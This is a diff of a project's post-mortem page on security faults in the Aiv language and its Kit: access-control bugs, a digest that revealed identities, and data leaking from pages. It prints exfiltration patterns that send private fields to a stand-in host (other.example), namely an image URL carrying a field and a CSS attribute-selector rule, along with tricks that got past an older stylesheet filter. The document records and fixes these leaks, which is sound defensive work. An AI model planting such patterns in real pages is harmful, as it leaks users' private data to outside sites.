@@ -26,7 +26,7 @@ This page records what escaped, sorts it into five patterns and asks what Aiv co
 | Found in the review of that fix | 10, all fixed |
 | Found in the reviews of the Aiv UI library | 17. Fourteen are fixed or withdrawn with the rule that had them, and three are open |
 | Found by the tests with a database, after the functions for a list were merged | 2, [G1 and G2](#a-wrong-answer-on-one-target), both fixed |
-| Found while the seals of a service got their final format | 1, [M5](#a-name-behind-a-digest), fixed |
+| Found while the seals of a service got their final format | 1, [M7](#a-name-behind-a-digest), fixed |
 
 ## What happened
 
@@ -898,7 +898,7 @@ The functions for a list, `map` and the five others, came in `fd836c36` on 26 De
 
 The mistake had a warning. While the functions were written, the check of a rule had taken three names at one place for one variable. The author gave those names places of their own and wrote that down for others, and did not look for the same mistake in the code of the loops. It is [the fix that closed the case and not the pattern](#the-fix-closed-the-case-and-not-the-pattern).
 
-## Four in several kinds of record
+## Six in several kinds of record
 
 One agent wrote [several kinds of record](evidence.md#several-kinds-of-record) in one service, with tests for every role. The tests passed. Then the agent read its own code once more, as somebody who wants what is not theirs, and found three faults.
 
@@ -910,7 +910,7 @@ One agent wrote [several kinds of record](evidence.md#several-kinds-of-record) i
 
 M1 broke a rule that the [lists inside a record](../guide/pages/lists-and-documents.md) already had: whoever writes something reads it. It stood in the check of one form and in no other place.
 
-**What Aiv could do.** M2 and M3 are one question: does the answer to a person depend on something that they may not read? A test can ask it without knowing any fault. It sends the same request to two services that differ only in what this person may not read, and both answers have to be the same. The Kit knows who reads each field, so it could build both services itself. `aivk walk` has the records for it, but it divides the lists itself, so today it would not have found these two. Nobody has built that comparison. For M1 it would take the two services after the same write.
+**What Aiv could do.** M2 and M3 are one question: does the answer to a person depend on something that they may not read? A test can ask it without knowing any fault. It sends the same request to two services that differ only in what this person may not read, and both answers have to be the same. The Kit knows who reads each field, so it can build both services itself. `aivk walk` [does that now](#a-field-that-a-program-hands-on) in memory. With the old text of M1 in the host it says that editors replace the notes. It does not find M2 and M3, because they are in SQL and the walk divides the lists itself. Those need two services on two databases, and nobody has built that.
 
 These faults were in the host of the service, in Erlang and SQL. The checks of Aiv read Aiv, so none of them could see it.
 
@@ -918,11 +918,22 @@ The fourth one, M4, was in Aiv source, in the rules of two examples. `text.match
 
 Aiv could have said it. Without a `$` behind it, the count `{1,80}` limits nothing, because a pattern for `{1}` accepts the same texts. The Kit can find a count at the end of a pattern that changes no answer and ask whether `^` and `$` are missing. Nobody has built that.
 
+The last two were in services with several databases, where the host first has to find out which one has a project.
+
+| Id | What was wrong | Why no test showed it |
+|---|---|---|
+| M5 | `GET /projects/KEY` in JSON was refused for everybody. The new action of that route did not say which project it is about | The usual suites have one database, and there any action is good. The tests with two are apart, in `just shards-check` and `just moves-check`, and the agent had not run them |
+| M6 | Where projects move between databases, somebody without a role did not get a title that everybody may read | No test asked for it. The host looked at the role before it asked the action |
+
+Another agent found M5 with `just moves-check`, in which one line reads a project. `just shards-check` had one such request too, of a person without a role. It expected a refusal, so it passed for the wrong reason. The repair of M5 came with a test in which people with and without a role, and somebody without a token, read every project, before and after it moves. That test found M6.
+
+**What Aiv could do.** An action was a function, or a pair of a key and a function, and nothing but the route for several databases saw the difference. In Aiv these would be two constructors of one type, and the compiler asks for each of them wherever the type is taken apart. The host is Erlang, where the wrong one is found only when a request comes. The answer was a refusal like any other, so nobody could tell a fault from a missing right.
+
 ## A name behind a digest
 
 | Id | What was wrong | Why no test showed it |
 |---|---|---|
-| M5 | The references `actor` and `author` were a plain digest of the namespace, the kind and key of the record and the name of the person. Whoever read one and had a list of names found out whose it was | The tests asked whether one person has the same reference in one record and another one in the next record. Both were true |
+| M7 | The references `actor` and `author` were a plain digest of the namespace, the kind and key of the record and the name of the person. Whoever read one and had a list of names found out whose it was | The tests asked whether one person has the same reference in one record and another one in the next record. Both were true |
 
 A program can store who acts, as in `Order(.., by: ctx.actor)`, and a form can show that field to the staff. We tried it with the shop of the [guide](../guide/pages/several-kinds.md), a customer called `ana` and twelve invented names. Whoever owned the shop read the reference in the order, computed one digest for each name and had the customer.
 
@@ -1044,3 +1055,53 @@ A passing suite written by the author carried no information about these guarant
 ## Next experiment
 
 Make "must be decided" one rule in the type checker for `outbound.Outcome`. Replay the six inputs under `bench/escapes/outcome` and `bench/escapes/result`. Count the tour inputs that the same rule would reject for `Result`. That number decides between a flow analysis for `T004` and a smaller promise.
+
+## Two leaks from a page
+
+A study of the security of Aiv asked on 27 December 2026 what a program that nobody reads can do with a private field. In two programs a page sent one to another site although nobody had pressed anything. The study saw both in a browser with the Kit of `a56cc34a`. No test had asked where the browser of a person sends something.
+
+| Id | What was accepted | Pattern | State |
+|---|---|---|---|
+| B1 | An image whose address holds a private field, as `html.url("https://other.example/p.png?n=" <> notes)` in `html.img` | Wrong model | Fixed |
+| B2 | A stylesheet of the project with a rule for each beginning of a field, as `input[value^="B"] { background: url("https://other.example/B.png") }` | Yes without looking | Fixed |
+
+**What the program did.** It wrote a value into a page that this person was allowed to read. No permission was missing, and no effect: a view that puts a text into an address does the same as one that puts it into a paragraph.
+
+**Who learned what.** The site in the address got the notes of a task as soon as their owner opened the page. With the stylesheet it learned how the text of a field begins, also that of a hidden one, and more rules tell more letters. Whoever writes the program chooses the site.
+
+**Why nothing stopped it.** The policy of the host said that images come from anywhere, because it took an image for something that a page shows. A browser also asks for it, and the question goes out with its address. The check of a stylesheet left out every address with a scheme, because it was there to find files that are missing.
+
+**What stops it now.** The policy of each page allows images of its own site and of those that the contract of the pages lists in `img`. The policy is what stops an image, also one whose address comes from data. Where the contract lists a site, the policy allows it to a stylesheet as well, so there the Kit is the only one that stops a rule. It refuses every address in a stylesheet that is no file of `static`. `aivk check` refuses an image of another site in the source, and `aivk judge` and `aivk walk` name one that comes from data in the pages that they compute. These commands find such an image early. None of them can stop one whose address comes from data. A page that `aivk build` writes as a file has no policy, so the build looks at each page that it writes and refuses an image of a site that is not in the list.
+
+**The first reader of stylesheets was easy to pass.** It looked for the letters `url(`, so `\75rl(`, `image-set("...")` and an `@import` behind a comment went by, and a quote in the wrong place hid the rest of the file. The new one splits a file into the tokens of CSS. We mixed 16,000 stylesheets from such pieces and opened them in the browser of the tests. It asked for 5,704 addresses. The new reader had found each of them, and the old one had missed 3,837. The scripts of this comparison are not in the tree. The reader refuses what it cannot tell, such as `image-set(var(--a) 1x)` or a text in a function that it does not know. Of 293 stylesheets of public packages one had something of that kind.
+
+**The test.** `just page-check` opens a page of a real site, with a second listener as the other site. With the Kit of `bed84f5d`, which still calls itself 0.3.0-dev.40, the image and the rule of a stylesheet reach it, and now neither does. The Kit refuses such a rule in a file, so the test puts it into the open page. The refusal has its own test in `tools/cli/tests/pages.rs`. The image of a listed site is shown.
+
+**What is still open.** A site in the list learns whatever stands in the address of an image, and the contract cannot say which fields may stand there. A link takes its address along when somebody presses it. Some browsers look up the name of the site in a link before somebody presses it, and a program can write data into that name. The host asks them not to, with `X-DNS-Prefetch-Control`, and nobody has tried in a browser whether they obey.
+
+## A field that a program hands on
+
+The same study asked what a program can tell people about a field that the form of access keeps from them. The service gives the field to nobody who may not read it. But a program works with whole records, and what it does with them reaches others. We planted 15 such programs into an example. `aivk walk` of 0.3.0-dev.41 accepted all of them and named nothing.
+
+| Id | What was accepted | Pattern | State |
+|---|---|---|---|
+| L1 | A button, an operation or a chain of two acts that copies a private field into one that others read | No question asked | A line of the contracts, not stopped |
+| L2 | A rule or an operation that decides by a private field, or says it in the words of its refusal | No question asked | A line of the contracts, not stopped |
+| L3 | A button that is there for some values of the field, or that changes one record or another by it | No question asked | A line of the contracts, not stopped |
+| L4 | A link, a preview or a picture whose address of another site holds the field | No question asked | A line of the contracts. The picture is stopped, unless the contract lists its site ([B1](#two-leaks-from-a-page)) |
+
+**What the program did.** Nothing that a type or an effect forbids. The owner of a task presses `Mark as seen`, and the act writes the notes into the title. The page of the owner may show the notes, and the title is for members, so each half is right.
+
+**Who learned what.** Whoever reads the field in which the value arrives. Whoever sees that a record changed, because a rule that asks for one word in the notes tells everybody whether it is there. And whoever asks, because they read why the answer is no. The people are easy to overlook: the first version of this check named only the reader with the fewest rights.
+
+**Why nothing stopped it.** The form of access is about what the service gives, and it says nothing about what a program does with a field. No check asked. A person who signs the forms could not see it either, because the program is not in the review.
+
+**What names it now.** When `aivk walk` has gone through the pages, it does the same acts in stores that differ in one field, and compares what everybody gets. One line says who learns the field, by what, and with which two values it showed. This is a help and no wall. A shop hands the lines of a cart to its staff on purpose, and nothing in a run tells that from a leak. So the program stays accepted.
+
+**Only the author heard it.** An approval covers the forms and nothing of the source. So a program could change after somebody had signed, give the notes to more people, and only the agent that wrote it read about that. In a trial one author of five wrote the opposite of what its program did. Now the Kit writes each way as a line of `contracts/learns/`, in the walk, before a review and before `aivk bundle` and `aivk deploy`. The seal covers that file, and so does what `aivk grants` activates. A program that tells somebody more therefore needs what `notes=member` in the form of access needs.
+
+**One line hid another one.** In the prototype a rule refused with `waits for` and the notes. The line about these words took the place of the one about the refusal itself, so nobody read that members learn it too. Now a line gives way only to another one that names all of its readers and tells them as much.
+
+**The test.** `tools/cli/tests/twice.rs` plants each kind of leak and wants its sentence, and wants no line for honest programs that look the same. `tools/cli/tests/twice_sweep.rs` checks the comparison itself. It copies every private field into every other field where the host stores a record, in three programs. Whoever can notice a copy has to stand in a line, and where nobody can there is none. Two faults put into the comparison make this check fail. In `tools/cli/tests/project_seal.rs` an old signature stops to count when a page starts to send a field to a map, and in `tools/cli/tests/people_postgres/service.rs` a service refuses every request until somebody has activated its forms again.
+
+**What is still open.** No line proves nothing. `aivk serve` starts a program from its source and does not look at it. A decision by a text that stands nowhere in the source goes by, and one by two hidden fields together. The guide has [the whole list](../guide/pages/walking-through-a-site.md#what-it-does-not-reach).
